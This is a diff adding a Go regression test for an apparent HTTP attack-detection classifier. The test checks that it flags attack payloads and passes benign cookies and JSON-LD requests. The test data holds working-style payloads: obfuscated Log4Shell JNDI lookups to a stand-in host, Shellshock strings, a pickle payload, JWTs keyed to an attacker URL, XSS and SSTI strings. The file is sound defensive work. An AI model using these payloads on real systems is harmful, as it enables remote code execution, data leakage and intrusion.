@@ -2292,3 +2292,110 @@ func TestV028ModernExploitPrimitivesAndJSONLDGuard(t *testing.T) {
 		}
 	}
 }
+
+func TestV0210WCPFalsePositiveAndLog4ShellRegressionGuards(t *testing.T) {
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
+
+	cases := []struct {
+		name    string
+		wantAtk bool
+		payload string
+	}{
+		// Log4Shell single-slash and obfuscated lookup variants (must detect)
+		{"log4shell_single_slash_ldap", true, `${jndi:ldap:/fake.domain:1389/a}`},
+		{"log4shell_single_slash_rmi", true, `${jndi:rmi:/fake.domain:1099/pentest}`},
+		{"log4shell_single_slash_dns_env", true, `${jndi:dns:/${env:COMPUTERNAME}.fake.domain/a}`},
+		{"log4shell_date_lookup_obf", true, `${${date:'j'}${date:'n'}${date:'d'}${date:'i'}:${date:'l'}${date:'d'}${date:'a'}${date:'p'}://fake.domain/z}`},
+		{"log4shell_nested_lower", true, `${${lower:${lower:jndi}}:${lower:rmi}://fake.domain/poc}`},
+		{"log4shell_k8s_default_lookup", true, `${j${k8s:k5:-ND}i${sd:k5:-:}ldap:/fake.domain:1389/o}`},
+		{"log4shell_double_colon_slash", true, `${j${loWer:Nd}i${uPper::}:/fake.domain:1389/poc}`},
+		// Shellshock & backtick/exec cmdexe variants (must detect)
+		{"shellshock_bin_eject", true, `() { :; }; /bin/eject`},
+		{"shellshock_bin_sleep", true, `() { :;}; /bin/sleep 20|/sbin/sleep 20`},
+		{"cmdexe_php_exec_backtick", true, `${exec(print(` + "`echo TEST`" + `))}`},
+		// True-positive pickle gASV & JWT tamper (must still detect)
+		{"pickle_case_sensitive_gASV", true, `gASVIAAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjAJpZJSFlFKULg==`},
+		{"jwt_https_attacker_jku", true, `eyJhbGciOiJSUzI1NiIsImprdSI6Imh0dHBzOi8vYXR0YWNrZXIudGxkL2tleXMuanNvbiJ9.eyJ1c2VyIjoicm9vdCJ9.sig`},
+		{"jwt_http_evil_x5u", true, `eyJhbGciOiJSUzI1NiIsIng1dSI6Imh0dHA6Ly9hdHRhY2tlci50bGQvY2VydC5wZW0ifQ.eyJyb2xlIjoiYWRtaW4ifQ.sig`},
+		{"xss_event_with_boundary", true, `<svg/onload=alert(1)>`},
+		{"xss_event_legacy_beforeactivate", true, `<div onbeforeactivate=alert(1)>`},
+		{"cmdi_bounded_rev", true, `127.0.0.1|rev`},
+		{"nosql_graphql_introspection_type", true, `{"query":"{ __type(name: \"User\") { fields { name } } }"}`},
+		{"ssti_twig_app_request_delimited", true, `{{app.request.query.get('cmd')}}`},
+
+		// Benign real-world HTTP parameters that previously caused massive WCP FPs (must be benign)
+		{"benign_akamai_rt_cookie", false, `"z=1&dm=united.com&si=c16cdae9-321c-4c8b-a395-5b9520293ba8&ss=lyfkikqg&sl=0&tt=0&bcn=%2F%2F173bf109.akstat.io%2F"`},
+		{"benign_json_escaped_https_cookie", false, `{"referer":"https:\/\/app.squareup.com\/","landing":"\/","date":1728351411}`},
+		{"benign_parsely_xpath_cookie", false, `{"url":"https://www.bloomberg.com/","x":802,"y":621,"xpath":"//*[@id=\"lede_1\"]/div[1]"}`},
+		{"benign_graphql_typename", false, "query MiniBagUrlQuery {\n  viewBagButton {\n    bagUrl\n    __typename\n  }\n}\n"},
+		{"benign_sessionkey_camelcase", false, `SessionKey=910f514d-0f4d-44b4-8e8b-b22a593d5500&Expires=25/06/2024 18:15:45`},
+		{"benign_akamai_bmsc_gasv", false, `C3D2DF4DF789054DD2467DBD688F293F~000000000000000000000000000000~YAAQj2jcFwobW2eRAQAATZCgaRiX4c/AByvQ8tUXZ5noMQoGDw1I4N7GasVtQWIRuPsm4KrHHDW6Sd3cd`},
+		{"benign_pipe_reviews_word", false, `account|reviews|captivated`},
+		{"benign_google_boq_zsh6", false, `ee=ADJUGe:nSzGM;ZMvdv:PHFPjb;ZSH6tc:QAvyLe;ZlOOMb:EQAhxc`},
+		{"benign_telemetry_app_request", false, `app.request.dp.price-calendar.product-detail-shown`},
+		{"benign_aem_etc_designs", false, `https://www.selfridges.com/GB/en/features/etc/designs/selfridges/app.css`},
+		{"benign_aem_etc_clientlibs", false, `https://food.fnr.sndimg.com/etc/clientlibs/assets/v3/css/fonts.css`},
+		{"benign_rs256_jwt_https_x5u", false, `eyJhbGciOiJSUzI1NiIsImprdSI6ImExNTY5NDk0NGMxUFJEIiwia2lkIjoiMSIsIng1YyI6bnVsbCwieDV1IjoiaHR0cHM6Ly93d3cucHVyZWZvcm11bGFzLmNvbS9jY3N0b3JlL3YxL3RlbmFudENlcnRDaGFpbiJ9.eyJpYXQiOjE3Mjg1ODAwMDB9.sig1234567890abcdef`},
+		{"benign_2char_dot_a", false, `a.`},
+		{"benign_2char_dot_c", false, `c.`},
+		{"benign_bare_0000_version", false, `0.0.0.0`},
+		{"benign_proto_rel_gif", false, `//www.shutterfly.com/application/log.gif`},
+		{"benign_jsonld_com_au", false, `{"@context":"https://schema.org","@type":"Product","url":"https://shop.example.com.au/item/1"}`},
+	}
+
+	for _, tc := range cases {
+		v := secvec.EmbedPayload2xString(tc.payload)
+		p := pm.PredictFast2x(v)
+		if p.IsAttack != tc.wantAtk {
+			t.Errorf("[%s] IsAttack=%v want=%v (pred=%s conf=%.3f atkProb=%.3f)", tc.name, p.IsAttack, tc.wantAtk, p.Label, p.Confidence, p.AttackProb)
+		}
+	}
+
+	// Full HTTP dissection / AnalyzeHTTP guards
+	t.Run("BenignLargeCookieJarAndReferer", func(t *testing.T) {
+		var ck strings.Builder
+		for i := 0; i < 35; i++ {
+			if i > 0 {
+				ck.WriteString("; ")
+			}
+			fmt.Fprintf(&ck, "c%d=val_%d_1728131424", i, i)
+		}
+		ck.WriteString(`; RT="z=1&dm=united.com&bcn=%2F%2F173bf109.akstat.io%2F"; referer=%7B%22referer%22%3A%22https%3A%5C%2F%5C%2Fapp.squareup.com%5C%2F%22%7D`)
+		req := "GET /shop/shoes?sort=popular HTTP/1.1\r\n" +
+			"Host: www.example.com\r\n" +
+			"User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36\r\n" +
+			"Referer: https://www.epicgames.com/id/login?lang=en-US&redirectUrl=https%3A%2F%2Fstore.epicgames.com%2Fen-US%2F\r\n" +
+			"Cookie: " + ck.String() + "\r\n\r\n"
+		rep := eng.AnalyzeHTTP([]byte(req), nil, secvec.FlowMeta{})
+		if len(rep.ParamHits) > 0 {
+			t.Errorf("expected 0 ParamHits on benign multi-cookie + SSO Referer request, got %+v", rep.ParamHits)
+		}
+	})
+
+	t.Run("RefererStillCatchesLog4Shell", func(t *testing.T) {
+		req := "GET / HTTP/1.1\r\n" +
+			"Host: target.local\r\n" +
+			"Referer: ${jndi:ldap:/fake.domain:1389/a}\r\n\r\n"
+		rep := eng.AnalyzeHTTP([]byte(req), nil, secvec.FlowMeta{})
+		if len(rep.ParamHits) == 0 {
+			t.Errorf("expected ParamHit for Log4Shell in Referer header, got 0")
+		}
+	})
+
+	t.Run("JSONLDBodyDoesNotTriggerDeserialization", func(t *testing.T) {
+		body := `{"@context":"https://schema.org","@type":"Product","name":"Sneaker","url":"https://shop.example.com.au/p/1"}`
+		req := fmt.Sprintf("POST /api/track HTTP/1.1\r\nHost: www.example.com\r\nContent-Type: application/json\r\nContent-Length: %d\r\n\r\n%s", len(body), body)
+		rep := eng.AnalyzeHTTP([]byte(req), nil, secvec.FlowMeta{})
+		if len(rep.ParamHits) > 0 {
+			t.Errorf("expected 0 ParamHits on benign JSON-LD POST body, got %+v", rep.ParamHits)
+		}
+	})
+}
+
